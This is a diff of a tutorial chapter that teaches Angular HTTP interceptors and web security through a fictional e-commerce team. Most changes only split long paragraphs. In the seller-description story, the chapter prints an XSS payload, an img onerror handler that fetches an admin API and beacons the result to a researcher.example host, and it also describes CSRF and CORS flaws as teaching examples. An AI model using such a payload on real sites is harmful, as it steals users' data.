@@ -28,7 +28,9 @@ Every QuickCart screen talks to the backend through `HttpClient`. In year 3, thi
 - errors arrive with no name;
 - attackers test seller content and the Admin app, which logs in with cookies.
 
-Modern Angular gives you one place to handle all of it: a short chain of **functional interceptors** around a **fetch-based backend**, with settings for each request carried by **`HttpContextToken`**. Around it is Angular's built-in security: escaping, sanitisation, XSRF support, CSP nonces and Trusted Types. This chapter builds QuickCart's production chain. It also explains why the safest token is one that the browser never sees.
+Modern Angular gives you one place to handle all of it: a short chain of **functional interceptors** around a **fetch-based backend**, with settings for each request carried by **`HttpContextToken`**. Around it is Angular's built-in security: escaping, sanitisation, XSRF support, CSP nonces and Trusted Types.
+
+This chapter builds QuickCart's production chain. It also explains why the safest token is one that the browser never sees.
 
 ## Words you need
 
@@ -56,7 +58,9 @@ One hard week brings five problems: logouts, unknown errors, weak networks and t
 
 ### Monday 09:00, year 3: the 401 storm
 
-It is Monday, 09:17. The support queue makes a sound, then another, and by 09:30 it does not stop. A support agent leans over the desk wall: "Is the site logging people out on purpose?" Every dashboard is green. But the feature that everybody was proud of at breakfast is silently signing QuickCart's most loyal customers out of their own accounts.
+It is Monday, 09:17. The support queue makes a sound, then another, and by 09:30 it does not stop. A support agent leans over the desk wall: "Is the site logging people out on purpose?" Every dashboard is green.
+
+But the feature that everybody was proud of at breakfast is silently signing QuickCart's most loyal customers out of their own accounts.
 
 **08:45.** The Storefront team releases **My QuickCart**, an account dashboard. When it loads, it sends **14 requests at the same time**: profile, addresses, orders, wishlist, loyalty points, coupons and more.
 
@@ -94,15 +98,21 @@ export class AuthInterceptor implements HttpInterceptor {
 }
 ```
 
-With one request at a time, it works. With fourteen at once, they all rush together. On Asha's phone it is worse. She is a shopper in the APAC (Asia and Pacific) test group with a cheap Android phone and weak data. Her 401 errors (not logged in) arrive slowly over four seconds. So some refreshes start *after* others have finished.
+With one request at a time, it works. With fourteen at once, they all rush together. On Asha's phone it is worse.
+
+She is a shopper in the APAC (Asia and Pacific) test group with a cheap Android phone and weak data. Her 401 errors (not logged in) arrive slowly over four seconds. So some refreshes start *after* others have finished.
 
 ### 11:40: "Something went wrong"
 
-Ishita opens her order **QC-20417** and sees *"Something went wrong. Please try again."* Her screenshot has no time and no reference number. In that hour, there are **11,000 errors** on `GET /api/orders/{id}`. "Which one is Ishita's?" Nobody knows. The Storefront never sends a `traceparent` header (the tracking ID), and the pop-up message throws away the response body that holds a `traceId`.
+Ishita opens her order **QC-20417** and sees *"Something went wrong. Please try again."* Her screenshot has no time and no reference number. In that hour, there are **11,000 errors** on `GET /api/orders/{id}`.
+
+"Which one is Ishita's?" Nobody knows. The Storefront never sends a `traceparent` header (the tracking ID), and the pop-up message throws away the response body that holds a `traceId`.
 
 ### 14:15: Asha's train
 
-Data from real users shows that **7%** of API calls from cheap phones in the APAC test group end with status `0`: the connection dropped. Product pages show an empty grid. By 14:40, Yash Saxena, the keen junior developer, has a pull request that adds `retry(3)` to every request. Riya reviews it kindly: "Good idea. But 'every request' includes `POST /api/orders`." Pallavi Shah, the payments lead, reads over her shoulder. "If the app retries a payment that I did not ask it to retry, we will have a long talk."
+Data from real users shows that **7%** of API calls from cheap phones in the APAC test group end with status `0`: the connection dropped. Product pages show an empty grid. By 14:40, Yash Saxena, the keen junior developer, has a pull request that adds `retry(3)` to every request.
+
+Riya reviews it kindly: "Good idea. But 'every request' includes `POST /api/orders`." Pallavi Shah, the payments lead, reads over her shoulder. "If the app retries a payment that I did not ask it to retry, we will have a long talk."
 
 ### 16:30: the seller description
 
@@ -113,11 +123,15 @@ A security researcher opens a seller account. Their product description contains
 <img src="x" onerror="fetch('/api/admin/me').then(r => r.text()).then(t => navigator.sendBeacon('https://researcher.example/c', t))">
 ```
 
-On the Storefront, Angular's sanitiser removes `onerror`. But the **listing review** screen in Admin uses a preview widget from another company. It writes the description straight into `element.innerHTML`. The attack code runs in a support agent's browser and sends the agent's profile to the attacker. The `HttpOnly` cookie was not stolen. "It did not need the cookie," Riya says. "It *was* the agent."
+On the Storefront, Angular's sanitiser removes `onerror`. But the **listing review** screen in Admin uses a preview widget from another company. It writes the description straight into `element.innerHTML`.
+
+The attack code runs in a support agent's browser and sends the agent's profile to the attacker. The `HttpOnly` cookie was not stolen. "It did not need the cookie," Riya says. "It *was* the agent."
 
 ### Friday: the pentest report
 
-One **High** finding (from a paid security test): *CSRF on `POST /api/refunds`.* Admin's session cookie was set to `SameSite=None` for an embedded reporting frame, and an old endpoint accepts form posts with no anti-forgery check. A hidden form on *any* website can refund an order while an agent is signed in. "In theory," says Vivek. "I do not accept theory when refunds are involved," says Pallavi.
+One **High** finding (from a paid security test): *CSRF on `POST /api/refunds`.* Admin's session cookie was set to `SameSite=None` for an embedded reporting frame, and an old endpoint accepts form posts with no anti-forgery check.
+
+A hidden form on *any* website can refund an order while an agent is signed in. "In theory," says Vivek. "I do not accept theory when refunds are involved," says Pallavi.
 
 ### The whiteboard
 
@@ -161,7 +175,9 @@ This section starts with `HttpClient` and interceptors. Then it covers tokens, e
 
 ### The backend: fetch is the default in v22
 
-Under the counter is the **backend**, the part that talks to the network. **In Angular 22, `FetchBackend` is the default.** So server-side rendering on Node does not need to imitate XHR, and `withFetch()` is **deprecated** (delete it). Fetch cannot report *upload* progress. So if you need a progress bar, switch back to XHR with `withXhr()` (shape only; check the HTTP guide for your version).
+Under the counter is the **backend**, the part that talks to the network. **In Angular 22, `FetchBackend` is the default.** So server-side rendering on Node does not need to imitate XHR, and `withFetch()` is **deprecated** (delete it).
+
+Fetch cannot report *upload* progress. So if you need a progress bar, switch back to XHR with `withXhr()` (shape only; check the HTTP guide for your version).
 
 ```text
 your code -> HttpClient -> interceptor chain
@@ -312,7 +328,9 @@ sequenceDiagram
 
 <details><summary>Answer</summary>
 
-Each tab has its own `AuthSession`, so both send a refresh with the same cookie. The first one changes the token. The second looks like a stolen token used again, and reuse detection signs Asha out of both tabs. The smallest fix: take a Web Lock, then check again whether another tab has already refreshed before you call the endpoint. The lasting fix is the BFF.
+Each tab has its own `AuthSession`, so both send a refresh with the same cookie. The first one changes the token. The second looks like a stolen token used again, and reuse detection signs Asha out of both tabs.
+
+The smallest fix: take a Web Lock, then check again whether another tab has already refreshed before you call the endpoint. The lasting fix is the BFF.
 
 </details>
 
@@ -327,7 +345,9 @@ ASP.NET Core describes errors in a standard shape called **Problem Details** (RF
   "traceId": "00-4bf92f3577b34da6a3ce929d0e0e4736-00f067aa0ba902b7-01" }
 ```
 
-Validation errors add an `errors` dictionary, which [Chapter 8](#ng-forms) puts onto form fields. QuickCart's error interceptor turns *every* failure into one `ApiError` object. It has a `kind` that the screen can switch on (`offline`, `timeout`, `validation`, `unauthenticated`, `server` and so on) plus a trace ID. In recent ASP.NET Core versions, `traceId` holds the full W3C ID. The 32 hex characters in the middle are the **trace ID**, which Application Insights stores as `operation_Id`. Show the first eight to the user ("Ref 4BF92F35"), and support finds the server trace in seconds.
+Validation errors add an `errors` dictionary, which [Chapter 8](#ng-forms) puts onto form fields. QuickCart's error interceptor turns *every* failure into one `ApiError` object. It has a `kind` that the screen can switch on (`offline`, `timeout`, `validation`, `unauthenticated`, `server` and so on) plus a trace ID.
+
+In recent ASP.NET Core versions, `traceId` holds the full W3C ID. The 32 hex characters in the middle are the **trace ID**, which Application Insights stores as `operation_Id`. Show the first eight to the user ("Ref 4BF92F35"), and support finds the server trace in seconds.
 
 **The everyday example:** a hospital wristband. A patient cannot explain their whole medical history, but anyone can read the band and find the right file. "Something went wrong" is like a patient with no band.
 
@@ -410,7 +430,9 @@ In the APAC test group, two retries with full jitter reduced visible failures on
 
 0.07 × 0.07 × 0.07 ≈ 0.03% of the time.
 
-QuickCart measured about **0.4%**, more than ten times worse. The reason is that failures **come in groups**. When Asha's train goes into a tunnel, the first try and both retries, all within about a second, fail together. Retries help with short problems, not with a tunnel. That is why the product page also shows a "Try again" button and does not retry for ever.
+QuickCart measured about **0.4%**, more than ten times worse. The reason is that failures **come in groups**. When Asha's train goes into a tunnel, the first try and both retries, all within about a second, fail together.
+
+Retries help with short problems, not with a tunnel. That is why the product page also shows a "Try again" button and does not retry for ever.
 
 > **Limits:** retries in the browser add load exactly when the server can least handle it. With two retries, an outage turns every shopper's request into three. So the server still needs its own retry limits and rate limits ([Design Patterns: retry with backoff and jitter](#dp-resilience/h-pattern-retry-with-exponential-backoff-and-jitter)). And a retry never makes an unsafe write safe.
 
@@ -424,7 +446,9 @@ QuickCart measured about **0.4%**, more than ten times worse. The reason is that
 
 ### Caching, and the SSR transfer cache
 
-When five widgets ask for the same category list within a second, you need one call, not five. QuickCart's **caching interceptor** keeps successful `GET`s for a short time (TTL, time to live) and shares requests that are *still running*. It is **turned on for each request** with a `CACHE_TTL_MS` token. A successful write deletes the saved reads of the same resource group. Do not cache:
+When five widgets ask for the same category list within a second, you need one call, not five. QuickCart's **caching interceptor** keeps successful `GET`s for a short time (TTL, time to live) and shares requests that are *still running*.
+
+It is **turned on for each request** with a `CACHE_TTL_MS` token. A successful write deletes the saved reads of the same resource group. Do not cache:
 
 - checkout prices or stock (old data is wrong);
 - personal data on shared machines (Gopal, an operations manager, runs Admin on a shared warehouse PC ten hours a day, so delete it on sign-out);
@@ -441,7 +465,9 @@ For everything else, HTTP caching with `Cache-Control` and `ETag` is free and sh
 
 > **Limits:** this cache lives in the memory of one tab. It does not survive a reload, is not shared across tabs and does not replace HTTP caching or a CDN. It exists to stop one page from asking the same question five times.
 
-When the server draws a product page ([Chapter 12](#ng-ssr)), it calls the product API. Without help, the browser would call it again during hydration. The **HTTP transfer cache** is part of `provideClientHydration()` and is set with `withHttpTransferCacheOptions(...)`. It puts the server's responses inside the HTML and uses them to answer the browser's identical requests. By default it caches `GET` and `HEAD` and skips requests with an `Authorization` header. A single request can turn it off with `transferCache: false`.
+When the server draws a product page ([Chapter 12](#ng-ssr)), it calls the product API. Without help, the browser would call it again during hydration. The **HTTP transfer cache** is part of `provideClientHydration()` and is set with `withHttpTransferCacheOptions(...)`.
+
+It puts the server's responses inside the HTML and uses them to answer the browser's identical requests. By default it caches `GET` and `HEAD` and skips requests with an `Authorization` header. A single request can turn it off with `transferCache: false`.
 
 > **Watch out!** The transfer cache puts response data *inside your HTML*. If Azure Front Door (a CDN) caches that HTML, every visitor gets the same data. Filter out `/api/me` and `/api/cart` on any page that a CDN may cache.
 
@@ -484,13 +510,17 @@ This is the seller description from 16:30, through each path:
 - do it only for values *you* built from checked parts, in one small reviewed function;
 - use an ESLint `no-restricted-syntax` rule to flag `bypassSecurityTrust`.
 
-Angular only protects Angular. The seller description is also used in emails, the mobile app and a data feed to partners. So Vivek's API cleans it **when it is saved**, with an allow-list sanitiser (only listed tags pass; for .NET, a library such as HtmlSanitizer; check that it fits your needs). New features accept Markdown instead of HTML. With two separate layers, one mistake does not become a data breach.
+Angular only protects Angular. The seller description is also used in emails, the mobile app and a data feed to partners. So Vivek's API cleans it **when it is saved**, with an allow-list sanitiser (only listed tags pass; for .NET, a library such as HtmlSanitizer; check that it fits your needs).
+
+New features accept Markdown instead of HTML. With two separate layers, one mistake does not become a data breach.
 
 > **Small test:** Sellers can now attach a product video. A pull request adds: `this.url = sanitizer.bypassSecurityTrustResourceUrl('https://www.youtube-nocookie.com/embed/' + seller.videoId)`. The first part of the URL is fixed. Is it safe?
 
 <details><summary>Answer</summary>
 
-Not yet. `videoId` is input from the seller. A value like `x?autoplay=1&...` or one with `/../` can point the video frame somewhere else on that host, and the bypass tells Angular to stop checking. Check first: accept only IDs that match a strict pattern (for example `^[A-Za-z0-9_-]{11}$`) and reject everything else. Build the URL in one small reviewed function that the lint rule allows. The bypass is only acceptable after the value is limited to parts you control.
+Not yet. `videoId` is input from the seller. A value like `x?autoplay=1&...` or one with `/../` can point the video frame somewhere else on that host, and the bypass tells Angular to stop checking.
+
+Check first: accept only IDs that match a strict pattern (for example `^[A-Za-z0-9_-]{11}$`) and reject everything else. Build the URL in one small reviewed function that the lint rule allows. The bypass is only acceptable after the value is limited to parts you control.
 
 </details>
 
@@ -510,7 +540,9 @@ A **nonce** is a random value, new for each response, that marks the inline scri
 
 Many static single-page apps accept `style-src 'unsafe-inline'`, because injected styles are much less dangerous than scripts.
 
-**Trusted Types** goes further. The browser refuses *any* plain string in a dangerous place (`innerHTML`, `script.src`, `eval`) unless it came from a named, approved **policy**. That would have completely stopped the Admin widget problem. Angular includes its own policies. Turn them on with `require-trusted-types-for 'script'; trusted-types angular angular#bundler`. A real bypass also needs `angular#unsafe-bypass`, so the header shows that you bypass. Check the Security guide for the current policy names.
+**Trusted Types** goes further. The browser refuses *any* plain string in a dangerous place (`innerHTML`, `script.src`, `eval`) unless it came from a named, approved **policy**. That would have completely stopped the Admin widget problem.
+
+Angular includes its own policies. Turn them on with `require-trusted-types-for 'script'; trusted-types angular angular#bundler`. A real bypass also needs `angular#unsafe-bypass`, so the header shows that you bypass. Check the Security guide for the current policy names.
 
 **One exception to know: a nonce in a cached page.** A nonce only works if nobody can guess it, and it is new for each response. If Front Door caches a server-rendered product page, every visitor gets the same nonce until the cache expires. For public pages that can be cached, use hashes. Or accept the weaker protection on purpose and keep user HTML off those pages.
 
@@ -538,7 +570,9 @@ sequenceDiagram
   BFF-->>AG: 200 refund accepted
 ```
 
-Set it up with `withXsrfConfiguration({ cookieName, headerName })`. The defaults, `XSRF-TOKEN` and `X-XSRF-TOKEN`, match the single-page app setup described in the ASP.NET Core documents. By default, Angular adds the header **only to requests that change data (such as `POST`) to relative URLs**, never to `GET`/`HEAD` or full URLs. That is one more reason to keep Admin's API on the same origin. Also, `HttpClient` only does the browser half: **the server must send the cookie and check the header.**
+Set it up with `withXsrfConfiguration({ cookieName, headerName })`. The defaults, `XSRF-TOKEN` and `X-XSRF-TOKEN`, match the single-page app setup described in the ASP.NET Core documents. By default, Angular adds the header **only to requests that change data (such as `POST`) to relative URLs**, never to `GET`/`HEAD` or full URLs.
+
+That is one more reason to keep Admin's API on the same origin. Also, `HttpClient` only does the browser half: **the server must send the cookie and check the header.**
 
 **Special cases:**
 
@@ -584,7 +618,9 @@ The browser holds only a cookie with no readable information. The BFF signs in, 
 - **Admin** moves to a BFF now.
 - **The Storefront** gets single-flight refresh tonight (access token in memory, refresh token in an `HttpOnly` cookie limited to `/auth`) and a full BFF next quarter.
 
-**The everyday example:** a safe at a hotel reception. You do not carry your passport around the city. You carry a room key that is useless outside the hotel. The example is not perfect: anyone already inside your room (an XSS on your origin) can still ask reception for things in your name. The 16:30 attack did exactly that.
+**The everyday example:** a safe at a hotel reception. You do not carry your passport around the city. You carry a room key that is useless outside the hotel.
+
+The example is not perfect: anyone already inside your room (an XSS on your origin) can still ask reception for things in your name. The 16:30 attack did exactly that.
 
 > **Limits:** with a BFF, tokens cannot be stolen from the browser. But it does not make the browser trustworthy. Injected script can still call the BFF as the user while the page is open. The BFF is also in the path of every request, so it needs the health checks and on-call support of any API.
 
@@ -615,7 +651,9 @@ sequenceDiagram
 
 RFC 9700 deprecates the old implicit flow. When there really is no server for a BFF, **MSAL Angular** (`@azure/msal-angular` with `@azure/msal-browser`) is Microsoft's supported way to sign in with **Microsoft Entra ID**. It gives `MsalGuard` and a *class-based* `MsalInterceptor`, registered with `withInterceptorsFromDi()`. Check its docs for the version that supports your Angular major version.
 
-**CORS** is how a server allows another origin to read its responses. JSON bodies, `Authorization` and custom headers like `traceparent` cause an `OPTIONS` **preflight** (a check request first). With cookies, the server must name the exact origin and send `Access-Control-Allow-Credentials: true`. CORS protects *browsers*, not servers (`curl` ignores it). The easiest rule is to need none: a BFF on the same origin.
+**CORS** is how a server allows another origin to read its responses. JSON bodies, `Authorization` and custom headers like `traceparent` cause an `OPTIONS` **preflight** (a check request first). With cookies, the server must name the exact origin and send `Access-Control-Allow-Credentials: true`.
+
+CORS protects *browsers*, not servers (`curl` ignores it). The easiest rule is to need none: a BFF on the same origin.
 
 > **Watch out!** The most dangerous CORS bug is a server that copies whatever `Origin` arrives into `Access-Control-Allow-Origin` and also allows cookies. Then *any* website can read responses for a signed-in user. Allow a fixed list of origins, never a copied one.
 
